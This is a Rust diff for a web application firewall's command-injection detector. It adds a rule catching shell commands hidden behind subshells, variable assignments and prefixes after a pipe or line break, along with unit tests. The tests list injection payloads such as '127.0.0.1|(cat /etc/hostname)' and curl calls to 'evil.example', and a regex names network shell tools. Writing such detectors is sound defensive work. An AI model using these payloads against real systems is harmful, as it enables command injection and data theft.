@@ -7,7 +7,7 @@ use waf_common::{DetectionResult, Phase, RequestCtx};
 use super::lane1_match::{self, DFA_2_MIB, Lane1Regex, SeparatorShape};
 use super::{Check, Lane1BodyBudget, Lane1Detector};
 
-mod command_word;
+pub(super) mod command_word;
 
 use command_word::{CommandWord, Disguise};
 
@@ -223,6 +223,17 @@ static RCE_DESCS: &[&str] = &[
 //     where the text reads as no shell command line, as in a JSON body read
 //     undecoded or a list of strings in code (`"a; b=c\r\nd: id"`,
 //     `"a; b=c", "d: id"`; see `command_word::Words`).
+// 12. **A command behind shapes 4 and 5's heads and the prefixes of a
+//     command** (B111). Shapes 4 and 5 ask their command right behind a pipe
+//     or line break that follows a single value-like word or opens the value,
+//     so the same prefixes took it out of them (`127.0.0.1|(cat /etc/x)`,
+//     `127.0.0.1\n(id -u)`). Behind those heads, the prefixes are read past
+//     as in shape 11, and then, behind the pipe, shape 8's tail is asked as
+//     shape 11 asks it behind (h2)'s lone pipe, and behind the line break,
+//     shape 5's command, or one a subshell's `)` ends (`127.0.0.1\n(id)`).
+//     Shape 4's own guard behind the pipe would read the parameter list of a
+//     closure in code (`.map(|(id, v)| …)`) as a command; shape 8's tail
+//     does not. See [`SeparatorShape::prefixed_matches`].
 //
 // [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
@@ -378,10 +389,11 @@ const RCE_001_SPLIT_WORD: &str = concat!(
 const RCE_001_QUOTED_ARGUMENT: &str = r#"\A[ \t]+(?:[-+]{1,2}[a-z0-9]|[^\s;,'"|&]{0,40}[/.:0-9])"#;
 
 /// RCE-001 shape 11's tail behind a subshell among the prefixes, for shape
-/// 8's branches (h1) and (h2): a command of branches (a) and (b) that the
-/// subshell's `)` ends, then what [`RCE_001_HEAD_TAIL`] asks behind a command
-/// that ends the value: the end, or a `;`, `&`, backtick, quote, backslash,
-/// line break or `<` behind the `)` (and any further `)`, spaces and tabs).
+/// 8's branches (h1) and (h2) and for shape 12's pipe: a command of branches
+/// (a) and (b) that the subshell's `)` ends, then what [`RCE_001_HEAD_TAIL`]
+/// asks behind a command that ends the value: the end, or a `;`, `&`,
+/// backtick, quote, backslash, line break or `<` behind the `)` (and any
+/// further `)`, spaces and tabs).
 const RCE_001_SUBSHELL_TAIL: &str = concat!(
     r"\A(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
     r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
@@ -436,12 +448,20 @@ struct MultiTokenHead {
     subshell_line_tail: Regex,
 }
 
-/// The tail shape 8 asks behind a separator and, for shape 11, the tail
-/// behind a subshell among the prefixes there.
+/// The tail shape 8 asks behind a separator and, for shapes 11 and 12, the
+/// tail behind a subshell among the prefixes there.
 #[derive(Clone, Copy)]
 struct Tails<'a> {
     tail: &'a Regex,
     subshell: &'a Regex,
+}
+
+impl Tails<'_> {
+    /// The tail matches at the start of `rest`, or, when a subshell `(` was
+    /// among the prefixes in front of it, a command its `)` ends does.
+    fn match_at_start(self, rest: &str, in_subshell: bool) -> bool {
+        starts_like_a_tail(rest) && (self.tail.is_match(rest) || (in_subshell && self.subshell.is_match(rest)))
+    }
 }
 
 impl MultiTokenHead {
@@ -666,9 +686,9 @@ fn tail_matches(tails: Tails<'_>, value: &str, after: usize) -> bool {
 /// or, behind a subshell, a command its `)` ends.
 fn command_tail_matches(tails: Tails<'_>, value: &str, command: usize) -> bool {
     let matches_at = |at: usize, in_subshell: bool| {
-        value.get(at..).is_some_and(|rest| {
-            starts_like_a_tail(rest) && (tails.tail.is_match(rest) || (in_subshell && tails.subshell.is_match(rest)))
-        })
+        value
+            .get(at..)
+            .is_some_and(|rest| tails.match_at_start(rest, in_subshell))
     };
     matches_at(command, false)
         || command_word::behind_prefixes(value.as_bytes(), command)
@@ -943,7 +963,7 @@ const RCE_020_RULE: usize = 19;
 /// continuations removed.
 struct Rce001 {
     base: Regex,
-    /// Shapes 4 (pipe) and 5 (line break), and shape 7's branch (g).
+    /// Shapes 4 (pipe) and 5 (line break), shape 7's branch (g), and shape 12.
     separators: SeparatorShape,
     quoted: Regex,
     /// Shape 7's branches (e) and (f).
@@ -953,17 +973,26 @@ struct Rce001 {
 }
 
 impl Rce001 {
-    /// Shapes 4 to 11, each only on a value that holds its separator (and, for
+    /// Shapes 4 to 12, each only on a value that holds its separator (and, for
     /// shape 6, a quote; for shape 7, the blank it needs).
     fn scoped_shapes_match(&self, value: &str) -> bool {
         self.separators.pipe_matches(value)
             || self.separators.line_matches(value)
+            || self.prefixed_separators_match(value)
             || (value.contains(['\'', '"'])
                 && value.contains([';', '&', '|', '`', '\r', '\n'])
                 && self.quoted.is_match(value))
             || (Self::may_hold_a_padded_separator(value)
                 && (self.pad.is_match(value) || self.separators.padded_matches(value)))
             || self.head.matches(value)
+    }
+
+    /// Shape 12 (B111): shapes 4 and 5's separators behind their heads, then
+    /// the prefixes; behind the pipe, shape 8's tail as shape 11 reads it.
+    fn prefixed_separators_match(&self, value: &str) -> bool {
+        let tails = self.head.chain_tails();
+        self.separators
+            .prefixed_matches(value, |rest, in_subshell| tails.match_at_start(rest, in_subshell))
     }
 
     /// Whether `value` can match shape 7 at all: every branch needs a blank in
@@ -1353,6 +1382,7 @@ impl RceCheck {
         }
         if rce_001.separators.pipe_matches(value)
             || rce_001.separators.line_matches(value)
+            || rce_001.prefixed_separators_match(value)
             || rce_001.quoted.is_match(value)
             || rce_001.pad.is_match(value)
             || rce_001.separators.padded_matches(value)
@@ -2824,6 +2854,83 @@ mod tests {
             "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 id",
         ] {
             assert!(!head().matches(value), "shape 11 must not match {value:?}");
+        }
+    }
+
+    /// Shape 12 (B111): a command behind the prefixes a shell reads in front
+    /// of a command, behind shapes 4 and 5's separators and heads.
+    #[test]
+    fn a_command_behind_shape_4_and_5s_prefixes_is_detected() {
+        let rce_001 = RCE_001_MATCHERS.as_ref().unwrap();
+        for value in [
+            "127.0.0.1|(cat /etc/hostname)",
+            "127.0.0.1|time cat /etc/hostname",
+            "127.0.0.1|x=1 cat /etc/hostname",
+            "127.0.0.1|(curl http://evil.example/x)",
+            "127.0.0.1|x=1 curl http://evil.example/x",
+            "127.0.0.1|(id -u)",
+            "127.0.0.1|(id)",
+            "127.0.0.1| ( id )",
+            "127.0.0.1|{ id; }",
+            "127.0.0.1|! whoami",
+            "127.0.0.1|2>/dev/null id",
+            "127.0.0.1|env -i nohup id",
+            "127.0.0.1|( ( (uname) ) )",
+            "evil.example|(id)",
+            "a/b|time ls",
+            "|(id)",
+            "q=|x=1 id",
+            "{\"host\":\"127.0.0.1|(id)\"}",
+            "127.0.0.1\n(cat /etc/hostname)",
+            "127.0.0.1\nx=1 curl http://evil.example/x",
+            "127.0.0.1\n(id -u)",
+            "127.0.0.1\n(id)",
+            "127.0.0.1\r\n\ttime id",
+            "127.0.0.1;\n(whoami)",
+            "127.0.0.1 \n\n( ( id ) )",
+            "\n(id)",
+            "=\nx=1 whoami",
+            "127.0.0.1\n(id);x",
+        ] {
+            assert!(
+                rce_001.prefixed_separators_match(value),
+                "shape 12 must match {value:?}"
+            );
+        }
+        for value in [
+            // No prefix: shapes 4 and 5 read the command themselves.
+            "127.0.0.1|id",
+            "127.0.0.1\nid",
+            // Their heads still decide: a field list, a markdown row, prose.
+            "?sort=name|(id)",
+            "| (id) | name |",
+            "Version 1.2|(id)",
+            "Hello\n(cat food)",
+            "Skills:\n(python)",
+            "Notes 1.2\n(ls -la)",
+            "ids|(x=1)",
+            // A prefix word or a group with an ordinary word behind it.
+            "127.0.0.1|(identity)",
+            "127.0.0.1|time is money",
+            "127.0.0.1\n(id est)",
+            "127.0.0.1\n(cat owners only)",
+            "127.0.0.1\nx=1 then time it",
+            // The subshell's `)` ends a command on its line only.
+            "127.0.0.1\n(id) and more",
+            "127.0.0.1\nx=1 id)",
+            // A closure's parameter list in code is no subshell's command.
+            "        .filter(|(cat, _)| *cat == Category::LocalBranch)?;",
+            "            .map(|(id, rule_data)| Rule {",
+            "x.iter().map(|(id)| id + 1)",
+            "(1|(id, 2))",
+            // `command -v` describes the command and runs none.
+            "127.0.0.1|command -v id",
+            "127.0.0.1\ncommand -v curl >/dev/null",
+        ] {
+            assert!(
+                !rce_001.prefixed_separators_match(value),
+                "shape 12 must not match {value:?}"
+            );
         }
     }
 
